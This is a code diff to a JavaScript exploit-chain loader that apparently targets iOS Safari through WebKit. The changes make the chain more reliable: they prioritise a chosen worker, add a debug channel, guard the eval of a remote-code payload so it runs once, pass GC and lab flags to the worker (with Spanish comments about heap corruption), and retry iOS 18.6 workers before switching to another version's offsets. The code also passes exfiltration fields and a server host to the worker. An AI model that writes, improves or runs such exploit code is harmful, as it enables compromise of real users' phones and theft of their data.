@@ -766,7 +766,13 @@ const dlopen_worker_blob = new Blob([dlopen_worker], { type: 'application/javasc
 const dlopen_worker_url = URL.createObjectURL(dlopen_worker_blob);
 const ios_version = parseIosVersion();
 const chain_target = classifyTarget(ios_version);
-const worker_plan = workerFallbackChain(ios_version);
+var worker_plan = workerFallbackChain(ios_version);
+try {
+  if (typeof window !== 'undefined' && window.__LAB_RECOMMENDED_WORKER__
+      && worker_plan.indexOf(window.__LAB_RECOMMENDED_WORKER__) < 0) {
+    worker_plan = [String(window.__LAB_RECOMMENDED_WORKER__)].concat(worker_plan.filter(function(w){ return w !== window.__LAB_RECOMMENDED_WORKER__; }));
+  }
+} catch (eW) {}
 var __exfilBoot = exfilFields();
 print('chain_boot: ios=' + (ios_version ? ios_version.join('.') : 'unknown')
     + ' safari=' + safariVersionMajor()
@@ -886,6 +892,9 @@ async function runWorkerAttempt(workerCode, workerFile) {
                     redirect();
                     finish(true);
                     break;
+                case 'dbg':
+                    try { console.log('[DBG] ' + (data.text || '') + ' @' + Date.now()); } catch (eC) {}
+                    break;
                 case 'stage1_failed':
                     print('stage1_failed on ' + workerFile + ' (' + (data.reason || '?') + ')', true);
                     try { worker.terminate(); } catch (e) {}
@@ -944,7 +953,11 @@ async function runWorkerAttempt(workerCode, workerFile) {
                 }
             }
             if (rceCode) {
-                try { eval(rceCode); } catch (e) {
+                try {
+                    if (globalThis.__DSW_MODULE_DONE__) throw new Error('module already evaluated');
+                    eval(rceCode);
+                    globalThis.__DSW_MODULE_DONE__ = true;
+                } catch (e) {
                     print('module eval error: ' + mod + ' ' + e, true);
                     if (!isIos186Plus(ios_version)) {
                         finish(false);
@@ -960,7 +973,12 @@ async function runWorkerAttempt(workerCode, workerFile) {
                     type: 'stage1_rce',
                     desiredHost,
                     randomValues,
-                    SERVER_LOG
+                    SERVER_LOG,
+                    // En iPhone se desactiva GC; si el entorno pide __DSW_GC_DISABLE__=false
+                    // (WebKit de escritorio) se salta para no corromper el heap.
+                    noGc: (typeof window !== 'undefined' && window.__DSW_GC_DISABLE__ === false),
+                    // En laboratorio (page) el worker salta la escritura iOS de GC.
+                    lab: (typeof window !== 'undefined' && (window.__DSW_LAB__ === true || window.__DSW_GC_DISABLE__ === false))
                 }, exfilFields()));
             } else {
                 var attempt = new check_attempt();
@@ -1076,6 +1094,15 @@ async function launchExploitChain() {
         if (wi > 0) print('worker fallback -> ' + candidate);
         const ok = await runWorkerAttempt(code, candidate);
         if (ok) return;
+        // Un worker con exp() que falla deja el heap tocado: antes de saltar a
+        // otro worker (offsets de otra iOS), reintentar el mismo en una instancia
+        // NUEVA (heap y random limpios). Esto evita el fallo de cadena 18.6 -> 18.7.
+        const retrySame = /18\.6/.test(candidate) && !/18\.7/.test(candidate);
+        if (retrySame) {
+            print('fresh retry same worker: ' + candidate, true);
+            const ok2 = await runWorkerAttempt(code, candidate);
+            if (ok2) return;
+        }
         if (wi + 1 < chain.length) {
             print('retrying with ' + chain[wi + 1], true);
         }
